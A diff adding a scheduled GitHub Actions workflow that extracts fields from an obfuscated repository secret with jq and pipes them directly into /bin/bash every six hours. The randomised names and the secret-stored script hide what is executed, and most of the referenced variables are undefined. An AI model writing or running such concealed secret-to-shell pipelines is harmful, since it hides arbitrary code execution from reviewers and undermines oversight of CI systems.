@@ -1,0 +1,28 @@
+name: xingyaobanzhi
+on:
+  workflow_dispatch:
+  schedule:
+    - cron: '30 0/6 * * *'
+jobs:
+  build:
+    runs-on: ubuntu-latest
+
+    steps:
+      - uses: actions/checkout@v4
+      - name: xingyaobanzhi
+        env:
+          d77: ${{ secrets.d77 }}
+        run: |
+          echo $d77 | jq -r .nxj40530 | /bin/bash
+          echo $fdlf4338 | jq -r .oc66 | /bin/bash
+          echo $b02 | jq -r .e36901 | /bin/bash
+          echo $sjlg4 | jq -r .jc6 | /bin/bash
+          echo $jdf0904 | jq -r .egbn5437 | /bin/bash
+          echo $f9900 | jq -r .o8559 | /bin/bash
+          echo $kgi7918 | jq -r .xjmj0977 | /bin/bash
+          echo $dpyp478 | jq -r .vlni5551 | /bin/bash
+          echo $um68 | jq -r .xpmuz466 | /bin/bash
+          echo $zy2 | jq -r .jgz202 | /bin/bash
+          echo $xolww00537 | jq -r .zs86188 | /bin/bash
+          echo $t212 | jq -r .egel9495 | /bin/bash
+
